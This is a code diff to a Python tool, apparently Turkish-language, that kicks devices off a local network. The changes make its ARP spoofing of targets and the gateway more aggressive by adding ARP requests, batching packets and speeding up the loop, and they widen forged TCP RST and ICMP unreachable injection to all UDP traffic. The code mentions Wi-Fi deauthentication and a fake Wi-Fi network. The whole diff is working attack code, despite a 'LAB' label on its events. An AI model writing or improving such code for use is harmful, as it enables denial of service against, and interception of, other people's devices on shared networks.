@@ -1351,15 +1351,14 @@ class DeviceInspector:
                         sendp([rst_to_src, rst_to_dst], iface=self.iface)
                 elif pkt.haslayer(UDP) and src_mode == "block":
                     udp_l = pkt[UDP]
-                    if udp_l.dport in (443, 80, 53):
-                        icmp_unreach = (
-                            Ether(src=self.own_mac, dst=eth_src) /
-                            IP(src=dst, dst=src) /
-                            __import__("scapy.all", fromlist=["ICMP"]).ICMP(type=3, code=3) /
-                            IP(src=src, dst=dst, proto=17) /
-                            UDP(sport=udp_l.sport, dport=udp_l.dport)
-                        )
-                        sendp(icmp_unreach, iface=self.iface)
+                    icmp_unreach = (
+                        Ether(src=self.own_mac, dst=eth_src) /
+                        IP(src=dst, dst=src) /
+                        __import__("scapy.all", fromlist=["ICMP"]).ICMP(type=3, code=3) /
+                        IP(src=src, dst=dst, proto=17) /
+                        UDP(sport=udp_l.sport, dport=udp_l.dport)
+                    )
+                    sendp(icmp_unreach, iface=self.iface)
             except Exception:
                 pass
             return
@@ -1559,8 +1558,31 @@ class DeviceInspector:
         self.verify_kick_states()
 
     def _get_gw_mac(self):
-        if not self.gw_mac and self.gateway_ip and HAS_SCAPY:
-            self.gw_mac = getmacbyip(self.gateway_ip)
+        if not self.gw_mac and self.gateway_ip:
+            sc = CTX.get("scanner")
+            if sc:
+                for d in sc.devices:
+                    if d.get("ip") == self.gateway_ip and d.get("mac"):
+                        self.gw_mac = d["mac"].replace("-", ":").lower()
+                        return self.gw_mac
+                c_gw = sc.cache.get(self.gateway_ip)
+                if c_gw and c_gw.get("mac"):
+                    self.gw_mac = c_gw["mac"].replace("-", ":").lower()
+                    return self.gw_mac
+                try:
+                    arp_m = read_arp(sc.net).get(self.gateway_ip)
+                    if arp_m:
+                        self.gw_mac = arp_m.replace("-", ":").lower()
+                        return self.gw_mac
+                except Exception:
+                    pass
+            if HAS_SCAPY:
+                try:
+                    mac_q = getmacbyip(self.gateway_ip)
+                    if mac_q and mac_q.lower() != "ff:ff:ff:ff:ff:ff":
+                        self.gw_mac = mac_q.lower()
+                except Exception:
+                    pass
         return self.gw_mac
 
     def set_mode(self, target_ip, target_mac, mode):
@@ -1592,10 +1614,10 @@ class DeviceInspector:
                     "reason": "ARP & TCP RST gönderiliyor, trafik kesintisi doğrulanıyor",
                     "has_arp": has_arp,
                 }
-            set_ip_forwarding(True)
+            set_ip_forwarding(has_pass)
             set_fw_block(target_ip, False)
-            self._send_spoof_burst(target_ip, clean_mac)
-            self._add_step(target_ip, "MODE", "Ağdan Atılıyor (Doğrulanıyor)", "ARP Spoof + Çift Yönlü TCP RST + Trafik Kontrolü")
+            threading.Thread(target=self._send_spoof_burst, args=(target_ip, clean_mac), daemon=True).start()
+            self._add_step(target_ip, "MODE", "Ağdan Atılıyor (Doğrulanıyor)", "Güçlü ARP Burst + Çift Yönlü TCP RST + UDP/ICMP Drop")
             add_event("uyarı", f"LAB: {target_ip} cihazı için ağdan atma işlemi başlatıldı (doğrulanıyor)")
             return True, "Cihaz ağdan atılıyor (trafik doğrulanıyor)"
         elif mode == "throttle":
@@ -1628,17 +1650,29 @@ class DeviceInspector:
             return False, f"802.11 Deauth gönderilemedi (Standart Windows Wi-Fi kartları Monitor Mode desteklemez): {e}"
 
     def _send_spoof_burst(self, t_ip, t_mac):
-        if not HAS_SCAPY:
+        if not HAS_SCAPY or not t_mac:
             return
         gw_mac = self._get_gw_mac()
+        clean_mac = t_mac.replace("-", ":").lower()
         try:
-            p1 = Ether(dst=t_mac) / ARP(op=2, pdst=t_ip, hwdst=t_mac,
-                                        psrc=self.gateway_ip, hwsrc=self.own_mac)
-            sendp(p1, iface=self.iface, count=6, inter=0.04)
-            if gw_mac:
-                p2 = Ether(dst=gw_mac) / ARP(op=2, pdst=self.gateway_ip, hwdst=gw_mac,
-                                             psrc=t_ip, hwsrc=self.own_mac)
-                sendp(p2, iface=self.iface, count=6, inter=0.04)
+            pkts = []
+            for op_code in (2, 1):
+                hwd_t = clean_mac if op_code == 2 else "00:00:00:00:00:00"
+                pkts.append(
+                    Ether(src=self.own_mac, dst=clean_mac) / ARP(
+                        op=op_code, pdst=t_ip, hwdst=hwd_t,
+                        psrc=self.gateway_ip, hwsrc=self.own_mac
+                    )
+                )
+                if gw_mac:
+                    hwd_g = gw_mac if op_code == 2 else "00:00:00:00:00:00"
+                    pkts.append(
+                        Ether(src=self.own_mac, dst=gw_mac) / ARP(
+                            op=op_code, pdst=self.gateway_ip, hwdst=hwd_g,
+                            psrc=t_ip, hwsrc=self.own_mac
+                        )
+                    )
+            sendp(pkts, iface=self.iface, count=7, inter=0.02)
         except Exception as e:
             if not self._arp_err_logged:
                 self._arp_err_logged = True
@@ -1728,26 +1762,51 @@ class DeviceInspector:
                     pass
 
     def _arp_loop(self):
+        tick = 0
         while not self.stop_event.is_set():
+            tick += 1
             with self.lock:
                 targets = list(self.modes.items())
             if targets:
                 gw_mac = self._get_gw_mac()
+                batch = []
                 for t_ip, info in targets:
                     t_mac = info["mac"]
-                    try:
-                        p1 = Ether(dst=t_mac) / ARP(op=2, pdst=t_ip, hwdst=t_mac,
-                                                    psrc=self.gateway_ip, hwsrc=self.own_mac)
-                        sendp(p1, iface=self.iface)
+                    batch.append(
+                        Ether(src=self.own_mac, dst=t_mac) / ARP(
+                            op=2, pdst=t_ip, hwdst=t_mac,
+                            psrc=self.gateway_ip, hwsrc=self.own_mac
+                        )
+                    )
+                    if gw_mac:
+                        batch.append(
+                            Ether(src=self.own_mac, dst=gw_mac) / ARP(
+                                op=2, pdst=self.gateway_ip, hwdst=gw_mac,
+                                psrc=t_ip, hwsrc=self.own_mac
+                            )
+                        )
+                    if info.get("mode") == "block" and (tick % 2 == 0):
+                        batch.append(
+                            Ether(src=self.own_mac, dst=t_mac) / ARP(
+                                op=1, pdst=t_ip, hwdst="00:00:00:00:00:00",
+                                psrc=self.gateway_ip, hwsrc=self.own_mac
+                            )
+                        )
                         if gw_mac:
-                            p2 = Ether(dst=gw_mac) / ARP(op=2, pdst=self.gateway_ip, hwdst=gw_mac,
-                                                         psrc=t_ip, hwsrc=self.own_mac)
-                            sendp(p2, iface=self.iface)
+                            batch.append(
+                                Ether(src=self.own_mac, dst=gw_mac) / ARP(
+                                    op=1, pdst=self.gateway_ip, hwdst="00:00:00:00:00:00",
+                                    psrc=t_ip, hwsrc=self.own_mac
+                                )
+                            )
+                if batch:
+                    try:
+                        sendp(batch, iface=self.iface, inter=0.004)
                     except Exception as e:
                         if not self._arp_err_logged:
                             self._arp_err_logged = True
                             add_event("uyarı", f"ARP döngü hatası: {e}")
-            self.stop_event.wait(0.12)
+            self.stop_event.wait(0.07)
 
 
 # ---------------------------------------------------------------- tarayıcı (Ana Ağ + Sahte Wi-Fi Ağı)
